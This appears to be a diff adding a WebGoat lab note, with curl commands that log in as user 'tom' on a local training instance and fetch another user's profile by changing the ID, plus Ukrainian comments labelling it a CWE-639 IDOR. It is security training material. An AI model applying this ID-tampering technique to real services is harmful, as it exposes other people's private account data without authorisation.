@@ -1,0 +1,14 @@
+$ curl -s -b jar.txt -d 'username=tom&password=cat' \
+      http://127.0.0.1:18080/WebGoat/IDOR/login
+
+$ curl -s -b jar.txt http://127.0.0.1:18080/WebGoat/IDOR/profile/2342388
+{
+  "lessonCompleted" : true,
+  "feedback" : "Well done, you found someone else's profile",
+  "output" : "{role=3, color=brown, size=large, name=Buffalo Bill,
+              userId=2342388}",
+  "assignment" : "IDORViewOtherProfile"
+}
+
+# автентифіковано як 'tom' (userId=2342384), але отримано профіль
+# ІНШОГО користувача (Buffalo Bill, userId=2342388) – CWE-639 IDOR
